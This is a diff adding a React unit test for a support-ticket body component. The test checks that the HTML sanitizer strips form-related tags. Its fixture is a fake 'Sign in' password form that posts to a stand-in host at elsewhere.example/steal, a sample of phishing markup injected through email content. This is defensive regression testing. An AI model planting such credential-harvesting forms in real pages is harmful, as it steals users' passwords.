@@ -90,4 +90,44 @@ describe("TicketBody", () => {
     expect(container.querySelector("img")?.getAttribute("onerror")).toBeNull();
   });
 
+  it("refuses form UI, which runs no code and is why FORBID_TAGS exists", () => {
+    // The finding this list answers: `<form>` and `<input>` execute nothing, so
+    // DOMPurify's defaults keep them — and rendered here that is a credential
+    // prompt built from a stranger's email, on the app's own URL. Measured
+    // through both passes on 2026-11-22: without `FORBID_TAGS` the markup below
+    // comes out byte-identical.
+    //
+    // Aimed at the *render* pass deliberately. The write pass has its own spec
+    // in `e2e/tickets-api-detail.spec.ts`, and the two are not interchangeable:
+    // a column written before this list existed — or by any path the write pass
+    // never ran on — still reaches this component, and this is the only thing
+    // in front of it.
+    const { container } = render(
+      <TicketBody
+        ticket={{
+          body: "plain",
+          bodyHtmlSanitized:
+            '<form action="https://elsewhere.example/steal" method="post">' +
+            '<fieldset><legend>Sign in</legend><label>Password</label>' +
+            '<input name="password" type="password"><button>Verify</button>' +
+            "</fieldset></form><dialog open>x</dialog><p>Real message</p>",
+        }}
+      />,
+    );
+
+    for (const tag of [
+      "form",
+      "input",
+      "button",
+      "fieldset",
+      "legend",
+      "label",
+      "dialog",
+    ]) {
+      expect(container.querySelector(tag)).toBeNull();
+    }
+    // And the ordinary markup beside it is untouched, which is what fails if
+    // somebody widens the list into stripping everything.
+    expect(screen.getByText("Real message")).toBeVisible();
+  });
 });
